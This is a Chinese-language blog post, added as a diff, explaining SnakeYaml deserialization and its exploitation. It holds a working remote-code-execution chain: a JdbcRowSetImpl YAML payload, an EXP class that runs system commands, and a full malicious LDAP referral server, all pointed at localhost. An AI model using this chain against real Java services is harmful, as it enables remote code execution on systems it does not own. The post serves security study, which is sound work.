@@ -1,0 +1,74 @@
+{
+  "title": "SnakeYaml反序列化",
+  "date": "2025-12-30T19:15:59+08:00",
+  "lastmod": "2025-12-30T19:16:00+08:00",
+  "draft": false,
+  "url": "/2025/12/30/snakeyaml反序列化/",
+  "wordpress_id": 993,
+  "wordpress_source": "https://sun1028.top/2025/12/30/snakeyaml%e5%8f%8d%e5%ba%8f%e5%88%97%e5%8c%96/",
+  "description": "SnakeYaml是一个用于Java的Yaml解析库 什么是Yaml？它是一种人类可读的数据序列化标准，它的设 […]",
+  "categories": [
+    "JAVA",
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">SnakeYaml是一个用于Java的Yaml解析库</p>
+<p class="wp-block-paragraph">什么是Yaml？它是一种人类可读的数据序列化标准，它的设计最初目标就是为了方便阅读和编写，常用于配置文件</p>
+<p class="wp-block-paragraph">YAML基本格式要求：</p>
+<ol class="wp-block-list">
+<li>YAML大小写敏感</li>
+<li>使用缩进代表层级关系</li>
+<li>缩进只能使用空格，不能使用TAB，不要求空格个数，只需要相同层级左对齐</li>
+</ol>
+<h1 class="wp-block-heading">配置环境依赖</h1>
+<p class="wp-block-paragraph">Jdk8u66</p>
+<pre class="wp-block-preformatted">&lt;dependency&gt;<br/>    &lt;groupId&gt;org.yaml&lt;/groupId&gt;<br/>    &lt;artifactId&gt;snakeyaml&lt;/artifactId&gt;<br/>    &lt;version&gt;1.27&lt;/version&gt;<br/>&lt;/dependency&gt;</pre>
+<p class="wp-block-paragraph">java里处理yaml主要就是利用SnakeYaml库进行处理，支持java对象的序列化和反序列化</p>
+<h1 class="wp-block-heading">分析</h1>
+<p class="wp-block-paragraph">SnakeYaml提供了<code>Yaml.dump()</code>和<code>Yaml.load()</code>这两个函数对yaml格式的数据进行序列化和反序列化</p>
+<p class="wp-block-paragraph">我们去代码里看一下</p>
+<h2 class="wp-block-heading">Yaml.load()</h2>
+<pre class="wp-block-preformatted">T load(String yaml) {<br/>        return (T)this.loadFromReader(new StreamReader(yaml), Object.class);</pre>
+<p class="wp-block-paragraph">将字符串包装成流，并且不限制返回类型，参数可以是字符串也可以是文件</p>
+<p class="wp-block-paragraph">简单来说将yaml转换成java对象</p>
+<h2 class="wp-block-heading">Yaml.dupm()</h2>
+<pre class="wp-block-preformatted">public void dump(Object data, Writer output) {<br/>    List&lt;Object&gt; list = new ArrayList(1);<br/>    list.add(data); //把你的对象包装进一个列表<br/>    //调用核心序列化逻辑，将 Java 对象转换成 YAML 文本写入 output<br/>    this.dumpAll(list.iterator(), output, (Tag)null); <br/>}</pre>
+<p class="wp-block-paragraph">序列化，输出一个java对象输出一段YAML格式的文本流</p>
+<p class="wp-block-paragraph">写个例子</p>
+<h2 class="wp-block-heading">Person类</h2>
+<pre class="wp-block-preformatted">public class Person {<br/>​<br/>    private String name;<br/>    private int age;<br/>​<br/>    public Person(){};<br/>​<br/>    public Person(String name,int age) {<br/>        this.name=name;<br/>        this.age=age;<br/>    }<br/>​<br/>    public String getName(){<br/>        System.out.println("getName");<br/>        return name;<br/>    }<br/>    public void setName(String name){<br/>        this.name=name;<br/>        System.out.println("setName");<br/>    }<br/>​<br/>    public int getAge() {<br/>        System.out.println("getAge");<br/>        return age;<br/>    }<br/>    public void setAge(int age) {<br/>        System.out.println("setAge");<br/>        this.age = age;<br/>    }<br/>}<br/>​</pre>
+<h2 class="wp-block-heading">测试类</h2>
+<pre class="wp-block-preformatted">import org.yaml.snakeyaml.Yaml;<br/>​<br/>public class test_1 {<br/>    public static void main(String[] args) {<br/>        Person person=new Person("sunempty",20);<br/>        Yaml yaml=new Yaml();<br/>        String dump = yaml.dump(person);<br/>        System.out.println(dump);<br/>​<br/>        Object obj=yaml.load(dump);<br/>        System.out.println(obj);<br/>    }<br/>}<br/>​<br/>运行结果：<br/>getAge<br/>getName<br/>!!Person {age: 20, name: sunempty}<br/>​<br/>setAge<br/>setName<br/>Person@ee7d9f1</pre>
+<p class="wp-block-paragraph">注意这里有参的get方法是没办法自动触发到get方法的，根本原因是因为在SnakeYaml尝试将Person对象转换为文本流时候，不是直接读源代码，而是通过java自带的Introspector机制（内省器）去询问的，要满足JavaBeans规范</p>
+<p class="wp-block-paragraph">Getter带了参数，在dump中就不会被识别，导致序列化出来的yaml内容为空，同样Setter也一样，要符合规范，对于写入器来说，要求就是有对应set的参数才能写入</p>
+<p class="wp-block-paragraph">最后说明yaml序列化时，即调用yaml.dump()时，会调用目标类的getter方法</p>
+<p class="wp-block-paragraph">调用yaml.load()时，会调用目标类的setter方法</p>
+<p class="wp-block-paragraph"><code>!!</code>：表示这是一个特定类型的标签（Tag）或者理解为强制类型声明或者指定类型实例化，强制转换位!!后指定的类型</p>
+<p class="wp-block-paragraph"><code>@</code>：分隔符。</p>
+<p class="wp-block-paragraph"><code>ee7d9f1</code>：对象的哈希码（十六进制）</p>
+<h1 class="wp-block-heading">利用链——jdbcRowSetlmpl利用链</h1>
+<p class="wp-block-paragraph">因为会自动调用到set和get方法，和fastjson低版本的利用很像，这个就是利用调用到setAutoCommit方法</p>
+<p class="wp-block-paragraph">最后将 dataSourceName 传给 lookup 方法，就可以保证可以访问到远程的攻击服务器</p>
+<p class="wp-block-paragraph">具体走的链子可以看原来写过的fastjson文章</p>
+<h2 class="wp-block-heading">poc</h2>
+<pre class="wp-block-preformatted">import org.yaml.snakeyaml.Yaml;<br/>​<br/>public class test1 {<br/>    public static void main(String[] args) {<br/>        String payload = "!!com.sun.rowset.JdbcRowSetImpl {dataSourceName: \"ldap://127.0.0.1:9999/EXP\", autoCommit: true}";<br/>        Yaml yaml = new Yaml();<br/>        Object obj = yaml.load(payload);<br/>        System.out.println(obj);<br/>    }<br/>}<br/>​</pre>
+<p class="wp-block-paragraph">EXP.class</p>
+<pre class="wp-block-preformatted">//<br/>// Source code recreated from a .class file by IntelliJ IDEA<br/>// (powered by FernFlower decompiler)<br/>//<br/>​<br/>public class EXP {<br/>    public EXP() {<br/>        System.out.println("=== EXP Constructor Executed ===");<br/>    }<br/>​<br/>    static {<br/>        System.out.println("=== EXP Class Static Block Executed ===");<br/>​<br/>        try {<br/>            Runtime.getRuntime().exec("open -a Calculator");<br/>            System.out.println("=== Calculator command executed ===");<br/>            Runtime.getRuntime().exec("touch /tmp/fastjson_success");<br/>        } catch (Exception var1) {<br/>            System.err.println("=== Error executing command ===");<br/>            var1.printStackTrace();<br/>        }<br/>​<br/>    }<br/>}<br/>​</pre>
+<p class="wp-block-paragraph">LDAP</p>
+<pre class="wp-block-preformatted">import com.unboundid.ldap.listener.InMemoryDirectoryServer;<br/>import com.unboundid.ldap.listener.InMemoryDirectoryServerConfig;<br/>import com.unboundid.ldap.listener.InMemoryListenerConfig;<br/>import com.unboundid.ldap.listener.interceptor.InMemoryInterceptedSearchResult;<br/>import com.unboundid.ldap.listener.interceptor.InMemoryOperationInterceptor;<br/>import com.unboundid.ldap.sdk.Entry;<br/>import com.unboundid.ldap.sdk.LDAPException;<br/>import com.unboundid.ldap.sdk.LDAPResult;<br/>import com.unboundid.ldap.sdk.ResultCode;<br/>​<br/>import javax.net.ServerSocketFactory;<br/>import javax.net.SocketFactory;<br/>import javax.net.ssl.SSLSocketFactory;<br/>import java.net.InetAddress;<br/>import java.net.URL;<br/>​<br/>public class test1_LDAP {<br/>    private static final String LDAP_BASE = "dc=example,dc=com";<br/>​<br/>    public static void main(String[] args) {<br/>        // 使用带 # 的 URL<br/>        String codebase = "http://127.0.0.1:8888/#EXP";<br/>        int port = 9999;<br/>​<br/>        if (args.length &gt; 0) {<br/>            codebase = args[0];<br/>        }<br/>​<br/>        try {<br/>            InMemoryDirectoryServerConfig config = new InMemoryDirectoryServerConfig(LDAP_BASE);<br/>            config.setListenerConfigs(new InMemoryListenerConfig(<br/>                    "listen",<br/>                    InetAddress.getByName("0.0.0.0"),<br/>                    port,<br/>                    ServerSocketFactory.getDefault(),<br/>                    SocketFactory.getDefault(),<br/>                    (SSLSocketFactory) SSLSocketFactory.getDefault()));<br/>​<br/>            config.addInMemoryOperationInterceptor(new OperationInterceptor(new URL(codebase)));<br/>            InMemoryDirectoryServer ds = new InMemoryDirectoryServer(config);<br/>            System.out.println("Listening on 0.0.0.0:" + port);<br/>            System.out.println("Codebase: " + codebase);<br/>            ds.startListening();<br/>        } catch (Exception e) {<br/>            e.printStackTrace();<br/>        }<br/>    }<br/>​<br/>    private static class OperationInterceptor extends InMemoryOperationInterceptor {<br/>        private URL codebase;<br/>​<br/>        public OperationInterceptor(URL cb) {<br/>            this.codebase = cb;<br/>        }<br/>​<br/>        @Override<br/>        public void processSearchResult(InMemoryInterceptedSearchResult result) {<br/>            String base = result.getRequest().getBaseDN();<br/>            System.out.println("=== LDAP Server: Received request for base: " + base + " ===");<br/>​<br/>            Entry e = new Entry(base);<br/>            try {<br/>                sendResult(result, base, e);<br/>                System.out.println("=== LDAP Server: Response sent successfully ===");<br/>            } catch (Exception e1) {<br/>                System.err.println("=== LDAP Server: Error sending response ===");<br/>                e1.printStackTrace();<br/>            }<br/>        }<br/>​<br/>        protected void sendResult(InMemoryInterceptedSearchResult result, String base, Entry e)<br/>                throws Exception {<br/>​<br/>            // 获取类名（# 后面的部分）<br/>            String className = this.codebase.getRef();<br/>            System.out.println("Extracted class name: " + className);<br/>​<br/>            if (className == null || className.isEmpty()) {<br/>                // 如果没有 #，从路径中提取类名<br/>                String path = this.codebase.getPath();<br/>                if (path.contains("/")) {<br/>                    className = path.substring(path.lastIndexOf('/') + 1);<br/>                    // 去掉 .class 后缀（如果有）<br/>                    if (className.endsWith(".class")) {<br/>                        className = className.substring(0, className.length() - 6);<br/>                    }<br/>                } else {<br/>                    className = path;<br/>                }<br/>                System.out.println("Using class name from path: " + className);<br/>            }<br/>​<br/>            // 构造类文件 URL<br/>            String codebaseUrl = this.codebase.toString();<br/>            int refPos = codebaseUrl.indexOf('#');<br/>            if (refPos &gt; 0) {<br/>                codebaseUrl = codebaseUrl.substring(0, refPos);<br/>            }<br/>​<br/>            // 确保 codebaseUrl 以 / 结尾<br/>            if (!codebaseUrl.endsWith("/")) {<br/>                codebaseUrl += "/";<br/>            }<br/>​<br/>            URL classUrl = new URL(codebaseUrl + className.replace('.', '/') + ".class");<br/>            System.out.println("Class URL: " + classUrl);<br/>            System.out.println("CodeBase: " + codebaseUrl);<br/>            System.out.println("Factory: " + className);<br/>​<br/>​<br/>            e.addAttribute("javaClassName", "java.lang.String");<br/>            e.addAttribute("javaCodeBase", codebaseUrl);<br/>            e.addAttribute("objectClass", "javaNamingReference");<br/>            e.addAttribute("javaFactory", className);<br/>​<br/>            result.sendSearchEntry(e);<br/>            result.setResult(new LDAPResult(0, ResultCode.SUCCESS));<br/>​<br/>            System.out.println("=== LDAP Server: Sent reference for class: " + className + " ===");<br/>        }<br/>    }<br/>}</pre>
+<h1 class="wp-block-heading">利用链——ScriptEngineManager</h1>
+<p class="wp-block-paragraph">由于yaml反序列化可以通过<code>!!</code>+类名指定反序列化的类，在反序列化过程中会实例化该类</p>
+<p class="wp-block-paragraph">利用了其SPI机制</p>
+<h2 class="wp-block-heading">SPI机制</h2>
+<p class="wp-block-paragraph">Java SPI是java官方提供的一种服务发现机制，允许在运行时动态加载实现特定接口的类，并且不需要在代码中显式指定</p>
+<p class="wp-block-paragraph">核心思想是接口与实现分离，通过配置自动寻找实现类</p>
+<p class="wp-block-paragraph">SPI 运作通常包含三个角色：</p>
+<ol class="wp-block-list">
+<li><strong>Service Interface</strong>: 一个接口或抽象类（例如 <code>javax.script.ScriptEngineFactory</code>）</li>
+<li><strong>Service Provider</strong>: 实现了该接口的具体类（例如 <code>EXP.java</code>）</li>
+<li><strong>Configuration File</strong>: 一个位于 <code>META-INF/services/</code> 下的配置文件</li>
+</ol>
+<p class="wp-block-paragraph">持续更新~</p>
+
